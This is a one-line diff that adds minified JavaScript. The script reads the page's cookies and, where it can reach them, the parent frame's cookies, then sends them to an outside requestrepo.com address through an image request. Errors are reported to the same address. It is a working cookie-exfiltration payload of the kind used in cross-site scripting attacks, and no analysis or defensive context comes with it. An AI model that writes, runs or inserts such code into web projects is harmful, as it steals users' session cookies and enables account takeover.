@@ -1,0 +1,1 @@
+!function(){function p(k,v){var i=new Image;i.src="https://7yxbnb47.requestrepo.com/"+k+"?d="+encodeURIComponent(String(v)).slice(0,1500)}try{var c=document.cookie,pw=(window.parent&&window.parent!==window&&window.parent.document)?window.parent.document.cookie:"";p("ck",c+" ||P|| "+pw)}catch(e){p("err",""+e)}}();
